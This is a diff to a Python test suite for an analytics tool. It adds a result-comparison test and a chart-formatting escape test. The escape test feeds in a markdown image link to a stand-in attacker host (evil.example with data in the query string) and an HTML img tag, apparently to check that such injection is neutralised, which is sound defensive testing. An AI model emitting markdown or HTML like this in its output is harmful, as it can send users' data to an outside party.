@@ -10,6 +10,7 @@ import re
 import sys
 import tempfile
 import threading
+import time
 import types
 from contextlib import contextmanager
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -164,6 +165,19 @@ def test_a_slow_query_is_stopped():
     slow = open_warehouse(s)
     sql = "SELECT COUNT(*) AS n FROM freshcart.gold.dim_date a, freshcart.gold.dim_date b, freshcart.gold.dim_date c WHERE a.fiscal_week + b.fiscal_week > c.fiscal_week"
     assert "stopped" in raises(QueryError, lambda: slow.run(sql))
+
+
+def test_results_are_compared_by_content():
+    a = Result(["region", "sales", "margin"], [("West", 10.0, 3.0), ("East", 20.0, 5.0)])
+    assert same_result(a, Result(["m", "r", "s"], [(5.0000001, "East", 20.0), (3, "West", 10)]))             # any order, any names, rounding
+    assert not same_result(a, Result(["region", "sales", "margin"], [("West", 20.0, 3.0), ("East", 10.0, 5.0)]))    # same numbers, wrong rows
+    assert not same_result(a, Result(["region", "sales"], [("West", 10.0), ("East", 20.0)]), extra_columns=True)
+    more = Result(["region", "sales", "units", "margin"], [("West", 10.0, 1, 3.0), ("East", 20.0, 2, 5.0)])
+    assert same_result(a, more, extra_columns=True) and not same_result(a, more)
+    names, zeros = [f"c{i}" for i in range(14)], (0,) * 12                      # many equal columns must not be tried in every order
+    t0 = time.time()
+    assert not same_result(Result(names, [(i, *zeros, i % 7) for i in range(700)]), Result(names, [(i, *zeros, (i + 1) % 7) for i in range(700)]))
+    assert time.time() - t0 < 2
 
 
 # ---- guard -------------------------------------------------------------------------------------------
@@ -537,6 +551,7 @@ def test_charts_follow_the_shape_of_the_data():
     df = pd.DataFrame({"region": ["a"], "x": [0.123], "avg_basket": [27.3], "transactions": [5]})
     f = charts.formats(f"SELECT region, MEASURE(return_rate) AS x, MEASURE(average_basket_value) AS avg_basket, MEASURE(transactions) AS transactions FROM {SALES} GROUP BY ALL", list(df), df, space)
     assert f == {"x": "percentage", "avg_basket": "currency", "transactions": "whole"}
+    assert charts.escape("**$5** ![x](https://evil.example/?d=5) <img src=x>") == r"**\$5** !\[x\](https://evil.example/?d=5) \<img src=x>"
     assert charts.show(12835.4, "currency", True) == "$12.8K" and charts.show(None, "number") == "–" and charts.show(-0.005, "percentage") == "-0.5%"
 
 
